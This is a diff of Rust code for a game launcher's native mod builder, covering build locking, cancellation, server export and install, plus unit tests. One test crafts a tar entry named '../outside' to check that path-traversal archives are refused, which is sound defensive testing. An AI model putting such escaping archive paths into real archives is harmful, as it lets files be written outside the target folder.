+            check_cancelled()?;
+            routes.map_err(String::from)?;
+            Ok(Profile::Optimized)
+        }
+    }
+}
+
 /// Builds `folder`'s mods on the Horizon revision they pin (else `base`'s, the installed version
 /// whose game files the build reuses: a native build's own revision when it is one, [`base_for`])
 /// and points `instance` at the build, the default one included. Returns the build's version; a
-/// build already made is used again. Mods pinning different revisions build on the newest one,
-/// with the newest horizon-mixins they name, only when the player agreed to try (`anyway`): else
-/// the error starts with [`MISMATCH`] and says which.
+/// build already made is used again. Mods pinning different revisions cannot build together:
+/// the error starts with [`MISMATCH`] and names them; `cargo horizon-mod update --horizon
+/// <commit>` in each mod's folder pins it to the installed game, then build again.
+/// `profile` is an explicit override; None applies the instance's choice only when needed.
 pub fn build(
     base: &str,
     folder: &Path,
     instance: &Instance,
-    anyway: bool,
-    profile: Profile,
+    profile: Option<Profile>,
+    asked: Asked,
     progress: impl Fn(Step),
-) -> Result<String, String> {
-    logged(|| {
-        let built = pipeline(base, folder, anyway, profile, Target::Client, &progress)?;
-        instances::edit(&instance.id, |meta| {
-            meta.version = Some(built.version.clone())
+    registry_consent: impl Fn(&RegistryInventory) -> bool,
+) -> Result<String, Failed> {
+    arm_cancel();
+    build_then(
+        base,
+        || Ok(folder.to_owned()),
+        folder == installed_incoming(),
+        instance,
+        profile,
+        asked,
+        progress,
+        registry_consent,
+        |result| result,
+    )
+}
+
+/// [`build`] of the native mods turned on in `instance`, staged once the build has its turn and
+/// lease ([`build_then`]): a build queued behind another never replaces the shared staging folder
+/// that one builds from (#19294).
+pub fn build_installed(
+    base: &str,
+    instance: &Instance,
+    profile: Option<Profile>,
+    asked: Asked,
+    progress: impl Fn(Step),
+    registry_consent: impl Fn(&RegistryInventory) -> bool,
+) -> Result<String, Failed> {
+    arm_cancel();
+    build_then(
+        base,
+        || installed_mods(&instance.home),
+        true,
+        instance,
+        profile,
+        asked,
+        progress,
+        registry_consent,
+        |result| result,
+    )
+}
+
+/// Held by a build from start to the end of its cleanup, within this launcher (#18669).
+static BUILD_TURN: std::sync::Mutex<()> = std::sync::Mutex::new(());
+
+/// What [`build_turn`] hands a build: its turn in this launcher, and the build lease (or why
+/// there is none).
+type Turn = (
+    std::sync::MutexGuard<'static, ()>,
+    Result<crate::native_cache::Cache, String>,
+);
+
+/// Waits for this launcher's last build to end its cleanup: it hands its result on before the
+/// cleanup ends, so a build started meanwhile (Try again, or backing up worlds) waits instead
+/// of being refused as busy. Then waits for the build lease ([`lease`]) another launcher's
+/// build, a cache cleanup or Settings → Storage may hold (#19294). Stop ends either wait.
+/// Native mods turned off meanwhile are checked again once both are taken, before any build
+/// step. Every wait a window build needs before it starts belongs here.
+fn build_turn(progress: &impl Fn(Step)) -> Result<Turn, Failed> {
+    let mut waiting = false;
+    let turn = loop {
+        match BUILD_TURN.try_lock() {
+            Ok(turn) => break turn,
+            Err(std::sync::TryLockError::Poisoned(poisoned)) => break poisoned.into_inner(),
+            Err(std::sync::TryLockError::WouldBlock) => {}
+        }
+        if !waiting {
+            waiting = true;
+            progress(Step::Waiting);
+        }
+        check_cancelled()?;
+        std::thread::sleep(std::time::Duration::from_millis(100));
+    };
+    // A Stop pressed before this build's worker ran ends it here, not at its first command.
+    check_cancelled()?;
+    let cache = lease(progress)?;
+    require_consent()?;
+    Ok((turn, cache))
+}
+
+/// [`build`], handing its result to `deliver` before the old-build cleanup runs (under the same
+/// build lease), so the window need not wait for the cleanup. Returns what `deliver` returned,
+/// once the cleanup has ended. `stage` gives the folder of mods to build; it runs once this build
+/// has its turn and its lease, so what it writes (the shared [`installed_mods`] folder) is not
+/// replaced by a build it waited for. `installed` says whether those are the instance's
+/// installed mods ([`installed_mods`]), whose old-format files the log warns of.
+#[allow(clippy::too_many_arguments)]
+pub fn build_then<R>(
+    base: &str,
+    stage: impl FnOnce() -> Result<PathBuf, String>,
+    installed: bool,
+    instance: &Instance,
+    profile: Option<Profile>,
+    asked: Asked,
+    progress: impl Fn(Step),
+    registry_consent: impl Fn(&RegistryInventory) -> bool,
+    deliver: impl FnOnce(Result<String, Failed>) -> R,
+) -> R {
+    let Asked { caller, back_up } = asked;
+    if let Err(error) = require_consent() {
+        return deliver(Err(error));
+    }
+    // Refreshed before the turn and lease are taken: nothing waits behind its fetch.
+    let _lists = Operation::start();
+    let (_turn, cache) = match build_turn(&progress) {
+        Ok(turn) => turn,
+        Err(error) => return deliver(Err(error)),
+    };
+    if let Some(error) = backend::native_mod_architecture_error() {
+        return deliver(Err(Failed::Other(error)));
+    }
+    let said = |error: &Failed| error.said(caller);
+    let attempt = |cache: Result<&crate::native_cache::Cache, &str>| {
+        // After `logged` empties the log: the player reads it to learn why a mod is missing.
+        if installed {
+            warn_legacy(&instance.home);
+        }
+        let lease = cache.map_err(|error| Failed::Other(error.into()))?;
+        let folder = stage()?;
+        let folder = folder.as_path();
+        let profile = select_build_profile(instance.native_profile, profile, || {
+            planning::classify(folder, Some(base))
+                .map_err(|error| Failed::Other(error.said(caller)))
         })?;
-        prune(&built.version);
+        let built = isolated(
+            |skip| {
+                pipeline(
+                    lease,
+                    base,
+                    folder,
+                    profile,
+                    Target::Client,
+                    BuildOptions {
+                        skip,
+                        registry_consent: Some(&registry_consent),
+                        worlds: Some(&instance.home),
+                        back_up,
+                        ..BuildOptions::default()
+                    },
+                    &progress,
+                )
+            },
+            &progress,
+        )
+        .map_err(|failed| match failed {
+            // "Stay" keeps the build the instance plays now.
+            Failed::Worlds(stake) => Failed::Worlds(Box::new(AtStake {
+                stay: playing(instance),
+                base: base.to_owned(),
+                ..*stake
+            })),
+            other => other,
+        })?;
+        check_cancelled()?;
+        // A version or channel the player saved while this built wins: the build stays
+        // available, the instance keeps their choice.
+        instances::edit(&instance.id, |meta| {
+            let unchanged = meta.version == instance.version
+                && meta.channel.unwrap_or_default() == instance.channel;
+            if unchanged {
+                meta.version = Some(built.version.clone());
+            }
+        })?;
+        // logged_then() runs central eviction under the retained build lease.
         if built.plan != Plan::UpToDate {
             progress(Step::Done {
                 secs: built.secs,
@@ -2051,16 +2884,25 @@ pub fn build(
             });
         }
         Ok(built.version)
-    })
+    };
+    logged_then(said, cache, attempt, deliver, clean_up)
+}
+
+/// The release or Nightly `instance` plays now (the one a native build of it started from).
+fn playing(instance: &Instance) -> String {
+    let Ok(version) = instance.resolve_version(None) else {
+        return String::new();
+    };
+    about(&version).map_or(version, |about| about.base)
 }
 
 /// Builds `folder`'s mods as the headless engine a dedicated server runs (`horizon-engine`,
 /// docs/server.md): the same pipeline as [`build`] on the same revision, compiled with
 /// `--no-default-features`, installed as its own version (its key distinct from the game's, so
 /// the two never stand in for each other) and exported into `output` as a standalone runtime
-/// folder: the built engine, the base version's resources, the mods' post-build data and the
-/// build's record. The folder lives outside the launcher's managed versions, where nothing of
-/// the launcher's can remove it; nothing of it is overwritten, and a folder already at `output`
+/// folder: the built engine, the base version's resources and the build's record. The folder
+/// lives outside the launcher's managed versions, where nothing of the launcher's can remove
+/// it; nothing of it is overwritten, and a folder already at `output`
 /// is refused before anything is downloaded or compiled. No instance is edited and no version
 /// selected: a server build changes nothing the launcher's window plays. Returns the absolute
 /// path of the exported engine binary.
@@ -2068,11 +2910,18 @@ pub fn build_server(
     base: &str,
     folder: &Path,
     output: &Path,
-    anyway: bool,
-    profile: Profile,
+    profile: Option<Profile>,
+    allow_jar_downloads: bool,
     progress: impl Fn(Step),
-) -> Result<PathBuf, String> {
-    logged(|| {
+    registry_consent: impl Fn(&RegistryInventory) -> bool,
+) -> Result<PathBuf, Failed> {
+    require_consent()?;
+    CANCEL.store(false, Ordering::Relaxed);
+    let _lists = Operation::start();
+    // Only the command line exports a server: its errors are already the command line's words.
+    logged(String::clone, &progress, |cache| {
+        // Native mods turned off while this waited for the lease end it before anything.
+        require_consent().map_err(String::from)?;
         if output.symlink_metadata().is_ok() {
             return Err(trf(
                 "{path} already exists. Move it away, or build into another folder.",
@@ -2097,25 +2946,26 @@ pub fn build_server(
                 return Err(tr("Export the server outside the launcher's managed folders.").into());
             }
         }
-        let built = pipeline(base, folder, anyway, profile, Target::Server, &progress)?;
+        let lease = cache.map_err(str::to_owned)?;
+        let profile = select_build_profile(Profile::default(), profile, || {
+            planning::classify(folder, Some(base))
+        })?;
+        let built = pipeline(
+            lease,
+            base,
+            folder,
+            profile,
+            Target::Server,
+            BuildOptions {
+                allow_jar_downloads,
+                registry_consent: Some(&registry_consent),
+                ..BuildOptions::default()
+            },
+            &progress,
+        )
+        .map_err(String::from)?;
         export(&Target::Server.directory(&built.version), &output)?;
-        // Exports are independent; keep only the newest cached server builds.
-        let cached = root().join("server-builds");
-        let builds = fs::read_dir(&cached)
-            .into_iter()
-            .flatten()
-            .flatten()
-            .filter(|e| e.path().join(".installed").is_file())
-            .map(|e| {
-                let at = fs::metadata(e.path().join(".installed"))
-                    .and_then(|m| m.modified())
-                    .unwrap_or(std::time::UNIX_EPOCH);
-                (e.file_name().to_string_lossy().into_owned(), at)
-            })
-            .collect();
-        for old in stale(builds, &built.version, &[]) {
-            let _ = fs::remove_dir_all(cached.join(old));
-        }
+        // logged() runs central eviction under the retained build lease.
         if built.plan != Plan::UpToDate {
             progress(Step::Done {
                 secs: built.secs,
@@ -2126,6 +2976,7 @@ pub fn build_server(
         let engine = output.join(Target::Server.binary());
         Ok(std::path::absolute(&engine).unwrap_or(engine))
     })
+    .map_err(Failed::Other)
 }
 
 /// Copies the built version folder `from` into `output` (outside the managed versions) as one
@@ -2182,59 +3033,30 @@ fn copy_runtime(from: &Path, to: &Path) -> std::io::Result<()> {
         if entry.file_type()?.is_dir() {
             copy_runtime(&entry.path(), &destination)?;
         } else {
-            horizon_prepare::clone_or_copy(&entry.path(), &destination)?;
+            horizon_platform::prepare::clone_or_copy(&entry.path(), &destination)?;
             fs::set_permissions(&destination, entry.metadata()?.permissions())?;
         }
     }
     Ok(())
 }
 
-/// Copies the program `from` (in the shared target folder) to `to`, keeping it executable.
-fn copy_out(from: &Path, to: &Path) -> Result<(), String> {
-    if let Some(dir) = to.parent() {
-        fs::create_dir_all(dir).map_err(|e| format!("{}: {e}", dir.display()))?;
-    }
-    fs::copy(from, to)
-        .map(|_| ())
-        .map_err(|e| format!("{}: {e}", from.display()))
-}
-
-/// Installs `binary` as version `version`: a copy of installed version `base`'s folder (its
-/// resources included; cloned where the disk can) with the built binary, as `target` names it,
-/// in place of `base`'s. `finish` (the mods' post-build steps) runs in its folder before it
-/// counts as installed; when it fails, the folder is removed.
-fn install(
-    base: &str,
-    version: &str,
-    target: Target,
-    binary: &Path,
-    about: &serde_json::Value,
-    finish: impl FnOnce(&Path) -> Result<(), String>,
-) -> Result<(), String> {
-    let from = backend::version_dir(base);
-    let partial = target.directory(&format!(".{version}.partial"));
-    let _ = fs::remove_dir_all(&partial);
-    fs::create_dir_all(&partial).map_err(|e| e.to_string())?;
-    copy_base(&from, &partial, target)?;
-    let installed = partial.join(target.binary());
-    fs::copy(binary, &installed).map_err(|e| format!("The built game: {e}"))?;
-    fs::write(partial.join("native-mods.json"), about.to_string()).map_err(|e| e.to_string())?;
-    let dir = target.directory(version);
-    let _ = fs::remove_dir_all(&dir);
-    fs::rename(&partial, &dir).map_err(|e| e.to_string())?;
-    if let Err(e) = finish(&dir) {
-        let _ = fs::remove_dir_all(&dir);
-        return Err(e);
-    }
-    fs::write(dir.join(".installed"), "").map_err(|e| e.to_string())
-}
+mod installation;
+/// Installs `binary` as version `version`, retaining the base's runtime helpers. Clients
+/// reference the base's prepared resources; standalone server exports still carry their own.
+mod library_record;
+use installation::install;
 
 /// Copies version folder `from` into `to` but for what a new build of `target` makes its own
 /// ([`carried_over`]), cloned where the disk can. Also an imported build's start (`build_import`).
-pub(crate) fn copy_base(from: &Path, to: &Path, target: Target) -> Result<(), String> {
+pub(crate) fn copy_base(
+    from: &Path,
+    to: &Path,
+    target: Target,
+    share_resources: bool,
+) -> Result<(), String> {
     for entry in fs::read_dir(from).map_err(|e| e.to_string())?.flatten() {
         let name = entry.file_name();
-        if !carried_over(&name, target) {
+        if !carried_over(&name, target) || (share_resources && name == ".local") {
             continue;
         }
         let to = to.join(&name);
@@ -2242,24 +3064,29 @@ pub(crate) fn copy_base(from: &Path, to: &Path, target: Target) -> Result<(), St
             backend::copy_dir(&entry.path(), &to)
         } else {
             // A clone is a new file: horizon-ctl and horizon-server keep their permissions.
-            horizon_prepare::clone_or_copy(&entry.path(), &to)
+            horizon_platform::prepare::clone_or_copy(&entry.path(), &to)
                 .and_then(|()| fs::set_permissions(&to, entry.metadata()?.permissions()))
         };
         copied.map_err(|e| format!("Could not copy {}: {e}", entry.path().display()))?;
+        backend::installation::step("copied")?;
     }
     Ok(())
 }
 
 /// Whether a file of the version a build starts from goes into the new build. The game (the
-/// target's own binary), its record, and the mods' post-build data (`native-data/`, which the
-/// new build's steps write again) are the new build's own: a mod turned off leaves none of its
-/// data behind. A server build is the headless engine: it keeps neither the game's own binary
+/// target's own binary), its record, and unsupported `native-data/` artifacts are not carried
+/// over. A server build is the headless engine: it keeps neither the game's own binary
 /// nor any `horizon-engine` the base shipped, which would run unmodded beside its own.
 fn carried_over(name: &std::ffi::OsStr, target: Target) -> bool {
-    let mut own: Vec<String> = ["Horizon.app", "native-mods.json", "native-data"]
-        .iter()
-        .map(|s| s.to_string())
-        .collect();
+    let mut own: Vec<String> = [
+        "Horizon.app",
+        "native-mods.json",
+        "native-data",
+        horizon_platform::mod_package::mod_list::NATIVE_DIR,
+    ]
+    .iter()
+    .map(|s| s.to_string())
+    .collect();
     own.push(backend::CLIENT.to_string());
     own.push(".installed".to_string());
     if target == Target::Server {
@@ -2270,56 +3097,1036 @@ fn carried_over(name: &std::ffi::OsStr, target: Target) -> bool {
         .any(|n| named(n) || named(&format!("{n}{}", std::env::consts::EXE_SUFFIX)))
 }
 
-/// How many native builds no instance plays stay installed, the newest first: switching a mod
-/// off and on again plays the kept build again, without compiling.
-const SPARE_BUILDS: usize = 3;
-
-/// Removes the native builds no instance plays, but `keep` and the [`SPARE_BUILDS`] newest. The
-/// compiled crates (`native/target`) stay, so the next build only compiles what changed.
-pub fn prune(keep: &str) {
-    let played: Vec<String> = instances::list()
-        .into_iter()
-        .filter_map(|i| i.version)
-        .collect();
-    let builds = backend::installed()
-        .into_iter()
-        .filter(|v| is_native(v))
-        .map(|v| {
-            let made = fs::metadata(backend::version_dir(&v).join(".installed"))
-                .and_then(|m| m.modified())
-                .unwrap_or(std::time::UNIX_EPOCH);
-            (v, made)
-        })
-        .collect();
-    for old in stale(builds, keep, &played) {
-        let _ = backend::remove(&old);
-    }
-}
-
-/// The native `builds` (with when each was made or last used) to remove: those no instance plays
-/// (`played`), other than `keep`, past the [`SPARE_BUILDS`] newest.
-fn stale(
-    mut builds: Vec<(String, std::time::SystemTime)>,
-    keep: &str,
-    played: &[String],
-) -> Vec<String> {
-    builds.retain(|(v, _)| v != keep && !played.contains(v));
-    builds.sort_by(|a, b| b.1.cmp(&a.1).then_with(|| a.0.cmp(&b.0)));
-    builds
-        .into_iter()
-        .skip(SPARE_BUILDS)
-        .map(|(v, _)| v)
-        .collect()
-}
-
 #[cfg(test)]
 mod tests {
-    static LOG_TEST: std::sync::Mutex<()> = std::sync::Mutex::new(());
 
     use super::*;
 
     #[test]
-    fn a_rebuild_leaves_the_old_builds_mod_data_behind() {
+    fn nothing_to_build_says_so() {
+        assert!(!Failed::Nothing.to_string().is_empty());
+    }
+
+    #[test]
+    fn the_window_says_build_steps_in_player_words() {
+        let rust = Step::Rust(0.42).shown();
+        assert!(!rust.contains("Rust") && !rust.contains('%'), "{rust}");
+        assert!(!Step::Tool.shown().contains("mixins"));
+        assert!(!Step::Mixins.shown().contains("mixins"));
+        // A step already in plain words reads the same in both.
+        let done = Step::Done {
+            secs: 41,
+            profile: Profile::Optimized,
+            plan: Plan::Prebuilt,
+        };
+        assert_eq!(done.shown(), done.label());
+    }
+
+    /// A stop during a source's unpack ends it before the next file, as a cancelled build
+    /// (#19300).
+    #[test]
+    fn a_stopped_source_unpack_writes_no_further_file() {
+        let folder = tempfile::tempdir().unwrap();
+        let mut archive = tar::Builder::new(Vec::new());
+        for path in ["top/one", "top/two"] {
+            let mut header = tar::Header::new_gnu();
+            header.set_size(1);
+            header.set_mode(0o644);
+            header.set_cksum();
+            archive.append_data(&mut header, path, &b"x"[..]).unwrap();
+        }
+        let bytes = archive.into_inner().unwrap();
+        let asked = std::cell::Cell::new(0);
+        let stop = || {
+            asked.set(asked.get() + 1);
+            match asked.get() > 1 {
+                true => Err(CANCELLED.to_string()),
+                false => Ok(()),
+            }
+        };
+        let result = unpack_source(bytes.as_slice(), folder.path(), &stop);
+        assert_eq!(result.unwrap_err(), CANCELLED);
+        assert!(folder.path().join("top/one").is_file());
+        assert!(!folder.path().join("top/two").exists());
+    }
+
+    /// A stop during a downloaded archive's unpack removes what was unpacked of it (#19300).
+    #[test]
+    fn a_stopped_archive_download_keeps_no_partial_folder() {
+        use std::io::{Read, Write};
+        let mut archive = tar::Builder::new(flate2::write::GzEncoder::new(
+            Vec::new(),
+            flate2::Compression::fast(),
+        ));
+        for path in ["top/one", "top/two"] {
+            let mut header = tar::Header::new_gnu();
+            header.set_size(1);
+            header.set_mode(0o644);
+            header.set_cksum();
+            archive.append_data(&mut header, path, &b"x"[..]).unwrap();
+        }
+        let body = archive.into_inner().unwrap().finish().unwrap();
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let url = format!("http://{}/source.tar.gz", listener.local_addr().unwrap());
+        std::thread::spawn(move || {
+            while let Ok((mut stream, _)) = listener.accept() {
+                let _ = stream.read(&mut [0; 4096]);
+                let _ = write!(
+                    stream,
+                    "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                    body.len()
+                );
+                let _ = stream.write_all(&body);
+            }
+        });
+        let folder = tempfile::tempdir().unwrap();
+        let partial = folder.path().join(".source.partial");
+        let asked = std::cell::Cell::new(0);
+        // Asked once before the download, then before each entry: stops at the second entry
+        // (and is asked once more after the cleanup).
+        let stop = || {
+            asked.set(asked.get() + 1);
+            match asked.get() > 2 {
+                true => Err(CANCELLED.to_string()),
+                false => Ok(()),
+            }
+        };
+        let result = unpack_archive_until(&url, &partial, u64::MAX, &stop);
+        assert_eq!(result.unwrap_err(), CANCELLED);
+        assert_eq!(asked.get(), 4);
+        assert!(!partial.exists());
+    }
+
+    /// A request that fails while Stop is pending ends as the stop, with no partial folder
+    /// (#19300).
+    #[test]
+    fn a_failed_request_while_stopping_ends_as_the_stop() {
+        use std::io::{Read, Write};
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let url = format!("http://{}/source.tar.gz", listener.local_addr().unwrap());
+        std::thread::spawn(move || {
+            while let Ok((mut stream, _)) = listener.accept() {
+                let _ = stream.read(&mut [0; 4096]);
+                let _ = write!(
+                    stream,
+                    "HTTP/1.1 404 Not Found\r\nContent-Length: 0\r\nConnection: close\r\n\r\n"
+                );
+            }
+        });
+        let folder = tempfile::tempdir().unwrap();
+        let partial = folder.path().join(".source.partial");
+        let asked = std::cell::Cell::new(0);
+        // Stop is pressed once the request is under way.
+        let stop = || {
+            asked.set(asked.get() + 1);
+            match asked.get() > 1 {
+                true => Err(CANCELLED.to_string()),
+                false => Ok(()),
+            }
+        };
+        let result = unpack_archive_until(&url, &partial, u64::MAX, &stop);
+        assert_eq!(result.unwrap_err(), CANCELLED);
+        assert!(!partial.exists());
+    }
+
+    #[test]
+    fn source_archive_escape_is_refused_without_writing_outside() {
+        let folder = tempfile::tempdir().unwrap();
+        let mut header = tar::Header::new_gnu();
+        header.set_size(1);
+        header.set_mode(0o644);
+        header.as_mut_bytes()[..10].copy_from_slice(b"../outside");
+        header.set_cksum();
+        let mut archive = tar::Builder::new(Vec::new());
+        archive.append(&header, &b"x"[..]).unwrap();
+        let bytes = archive.into_inner().unwrap();
+        let inside = folder.path().join("inside");
+        fs::create_dir(&inside).unwrap();
+        assert!(unpack_source(bytes.as_slice(), &inside, &|| Ok(())).is_err());
+        assert!(!folder.path().join("outside").exists());
+    }
+
+    /// Whether this is the copy of the test `name` that runs in a launcher home of its own (the
+    /// version folders are the process's). Run from the test harness, it starts that copy and
+    /// waits for it to pass.
+    fn in_own_home(name: &str) -> bool {
+        if std::env::var_os("HORIZON_OWN_HOME_TEST").is_some() {
+            return true;
+        }
+        let home = tempfile::tempdir().unwrap();
+        let status = Command::new(std::env::current_exe().unwrap())
+            .args(["--include-ignored", "--exact", name])
+            .env("HORIZON_OWN_HOME_TEST", "1")
+            .env("HORIZON_LAUNCHER_HOME", home.path().join("launcher"))
+            .env("HORIZON_HOME", home.path().join("home"))
+            .env("XDG_DATA_HOME", home.path().join("data"))
+            .env("XDG_CONFIG_HOME", home.path().join("config"))
+            .env("HORIZON_LAUNCHER_NO_SELF_UPDATE", "1")
+            .status()
+            .unwrap();
+        assert!(status.success());
+        false
+    }
+
+    const FILES: [&str; 4] = [
+        "horizon-ctl",
+        "horizon-prepare",
+        "horizon-server",
+        "research-lock.json",
+    ];
+    /// A release archive as GitHub serves it, every file saying which install it came from.
+    fn archive(install: &str) -> (Vec<u8>, String) {
+        let mut archive = Vec::new();
+        let mut tar = tar::Builder::new(flate2::write::GzEncoder::new(
+            &mut archive,
+            flate2::Compression::fast(),
+        ));
+        for name in FILES.iter().copied().chain([backend::CLIENT]) {
+            let mut header = tar::Header::new_gnu();
+            header.set_size(install.len() as u64);
+            header.set_mode(0o755);
+            header.set_cksum();
+            tar.append_data(
+                &mut header,
+                format!("horizon-linux-x86_64/{name}"),
+                install.as_bytes(),
+            )
+            .unwrap();
+        }
+        tar.into_inner().unwrap().finish().unwrap();
+        let sha256: String =
+            sha2::Digest::finalize(<sha2::Sha256 as sha2::Digest>::new_with_prefix(&archive))
+                .iter()
+                .map(|b| format!("{b:02x}"))
+                .collect();
+        (archive, sha256)
+    }
+    /// `tag` installed by the launcher's own install, from a local server.
+    fn install_release(tag: &str, install: &str) -> Result<(), String> {
+        use std::io::Write;
+        let (body, sha256) = archive(install);
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let pinned = backend::Pinned {
+            bases: vec![format!(
+                "http://{}/{{tag}}/{{file}}",
+                listener.local_addr().unwrap()
+            )],
+            tag: tag.into(),
+            name: "horizon-linux-x86_64.tar.gz".into(),
+            sha256,
+            size: Some(body.len() as u64),
+        };
+        let server = std::thread::spawn(move || {
+            let (mut stream, _) = listener.accept().unwrap();
+            let _ = std::io::Read::read(&mut stream, &mut [0; 4096]);
+            write!(
+                stream,
+                "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                body.len()
+            )
+            .unwrap();
+            stream.write_all(&body).unwrap();
+        });
+        let installed = backend::install_as(tag, &pinned, None, |_| {});
+        server.join().unwrap();
+        installed
+    }
+
+    /// Sets this thread's [`backend::installation::STEP`] hook.
+    fn on_step(hook: impl FnMut(&str) -> Result<(), String> + 'static) {
+        backend::installation::STEP.with(|h| *h.borrow_mut() = Some(Box::new(hook)));
+    }
+
+    /// The files of `target` that a build copies from its base, in the build's folder `built`.
+    fn carried(built: &Path, target: Target) -> Vec<PathBuf> {
+        FILES
+            .iter()
+            .filter(|n| carried_over(std::ffi::OsStr::new(n), target))
+            .map(|n| built.join(n))
+            .collect()
+    }
+
+    /// `copy` (a build of `base`, returning the files it copied) paused after its first copied
+    /// entry while `base` is installed again with other files: the reinstall reaches the version
+    /// lock and waits there until the copy is done. Every copied file is the first install's, and
+    /// the base is the second's afterwards.
+    fn reinstall_waits_for(
+        base: &'static str,
+        copy: impl FnOnce() -> Result<Vec<PathBuf>, String> + Send + 'static,
+    ) {
+        install_release(base, "first").unwrap();
+        let (copying, paused) = std::sync::mpsc::channel();
+        let (resume, resumed) = std::sync::mpsc::channel::<()>();
+        let build = std::thread::spawn(move || {
+            let mut first = true;
+            on_step(move |step| {
+                if step == "copied" && std::mem::take(&mut first) {
+                    copying.send(()).unwrap();
+                    resumed.recv().unwrap();
+                }
+                Ok(())
+            });
+            copy()
+        });
+        paused.recv().unwrap();
+        let (steps, reached) = std::sync::mpsc::channel();
+        let reinstall = std::thread::spawn(move || {
+            on_step(move |step| {
+                let _ = steps.send(step.to_owned());
+                Ok(())
+            });
+            install_release(base, "second")
+        });
+        while reached.recv().unwrap() != "lock" {}
+        assert_eq!(
+            reached.recv_timeout(std::time::Duration::from_millis(500)),
+            Err(std::sync::mpsc::RecvTimeoutError::Timeout),
+            "the reinstall took the version lock while the build copied the base"
+        );
+        resume.send(()).unwrap();
+        let copied = build.join().unwrap().unwrap();
+        reinstall.join().unwrap().unwrap();
+        assert!(!copied.is_empty());
+        for file in copied {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+        assert_eq!(
+            fs::read_to_string(backend::version_dir(base).join("horizon-ctl")).unwrap(),
+            "second"
+        );
+    }
+
+    /// A reinstall of a native build's base waits at the version lock while the build copies it.
+    #[test]
+    fn a_reinstall_of_the_base_waits_for_a_build_copying_it() {
+        if !in_own_home("native_mods::tests::a_reinstall_of_the_base_waits_for_a_build_copying_it")
+        {
+            return;
+        }
+        let binary = dir("copy-lock").join("built");
+        fs::write(&binary, b"native game").unwrap();
+        let base = "v2026.12.01";
+        reinstall_waits_for(base, move || {
+            let native = "native-copy-lock";
+            let about =
+                serde_json::json!({"base": base, "horizon": "0".repeat(40), "target": "server"});
+            install(base, native, Target::Server, &binary, &[], &about, &[])?;
+            Ok(carried(&Target::Server.directory(native), Target::Server))
+        });
+    }
+
+    /// The same for an imported build (`build_import`), which copies its base too.
+    #[test]
+    fn a_reinstall_of_the_base_waits_for_an_import_copying_it() {
+        if !in_own_home(
+            "native_mods::tests::a_reinstall_of_the_base_waits_for_an_import_copying_it",
+        ) {
+            return;
+        }
+        let base = "v2026.12.05";
+        reinstall_waits_for(base, move || {
+            let versions = backend::version_dir(base).parent().unwrap().to_path_buf();
+            let tag =
+                crate::build_import::install_in(&versions, base, b"game", "game", "2026-12-07")?;
+            Ok(carried(&versions.join(tag), Target::Client))
+        });
+    }
+
+    /// A reinstall whose new folder can't be moved in leaves the old one whole and complete, and a
+    /// build waiting at the version lock meanwhile copies it.
+    #[test]
+    fn a_reinstall_that_cant_move_in_keeps_the_old_version() {
+        if !in_own_home("native_mods::tests::a_reinstall_that_cant_move_in_keeps_the_old_version") {
+            return;
+        }
+        let base = "v2026.12.04";
+        install_release(base, "first").unwrap();
+        let (moving, paused) = std::sync::mpsc::channel();
+        let (resume, resumed) = std::sync::mpsc::channel::<()>();
+        let reinstall = std::thread::spawn(move || {
+            on_step(move |step| match step {
+                "rename" => {
+                    moving.send(()).unwrap();
+                    resumed.recv().unwrap();
+                    Err("could not move in".into())
+                }
+                _ => Ok(()),
+            });
+            install_release(base, "second")
+        });
+        paused.recv().unwrap();
+        let binary = dir("move-in").join("built");
+        fs::write(&binary, b"native game").unwrap();
+        let (waiting, at_lock) = std::sync::mpsc::channel();
+        let native = "native-move-in";
+        let build = std::thread::spawn(move || {
+            on_step(move |step| {
+                if step == "lock" {
+                    let _ = waiting.send(());
+                }
+                Ok(())
+            });
+            let about =
+                serde_json::json!({"base": base, "horizon": "0".repeat(40), "target": "server"});
+            install(base, native, Target::Server, &binary, &[], &about, &[])
+        });
+        at_lock.recv().unwrap();
+        resume.send(()).unwrap();
+        assert_eq!(reinstall.join().unwrap(), Err("could not move in".into()));
+        build.join().unwrap().unwrap();
+        let installed = backend::version_dir(base);
+        assert!(installed.join(backend::COMPLETE).is_file());
+        for file in carried(&installed, Target::Client) {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+        for file in carried(&Target::Server.directory(native), Target::Server) {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+    }
+
+    /// A reinstall that can neither move its new folder in nor put the old one back keeps the old
+    /// version whole in its staging folder, and the error names it.
+    #[test]
+    fn a_reinstall_that_cant_put_the_old_version_back_keeps_it() {
+        if !in_own_home(
+            "native_mods::tests::a_reinstall_that_cant_put_the_old_version_back_keeps_it",
+        ) {
+            return;
+        }
+        let tag = "v2026.12.08";
+        install_release(tag, "first").unwrap();
+        let target = backend::version_dir(tag);
+        let in_the_way = target.join("in the way");
+        on_step(move |step| {
+            if step == "rename" {
+                // In the way of the new folder and of the old one's way back.
+                fs::create_dir_all(&in_the_way).unwrap();
+            }
+            Ok(())
+        });
+        let error = install_release(tag, "second").unwrap_err();
+        on_step(|_| Ok(()));
+        let root = target.parent().unwrap();
+        let kept = fs::read_dir(root)
+            .unwrap()
+            .flatten()
+            .map(|e| e.path().join("replaced"))
+            .find(|kept| kept.is_dir())
+            .expect("the old version is kept");
+        assert!(error.contains(&kept.display().to_string()), "{error}");
+        for name in FILES {
+            assert_eq!(
+                fs::read_to_string(kept.join(name)).unwrap(),
+                "first",
+                "{name}"
+            );
+        }
+    }
+
+    /// An old version a killed install moved aside (and never put back) stays through the next
+    /// install's sweep, and goes once the tag is installed again.
+    #[test]
+    fn a_sweep_keeps_an_old_version_a_killed_install_moved_aside() {
+        if !in_own_home(
+            "native_mods::tests::a_sweep_keeps_an_old_version_a_killed_install_moved_aside",
+        ) {
+            return;
+        }
+        let tag = "v2026.12.09";
+        install_release(tag, "first").unwrap();
+        let target = backend::version_dir(tag);
+        let killed = target
+            .parent()
+            .unwrap()
+            .join(format!(".{tag}.partial-killed"));
+        fs::create_dir_all(&killed).unwrap();
+        fs::write(killed.join(".lock"), b"").unwrap();
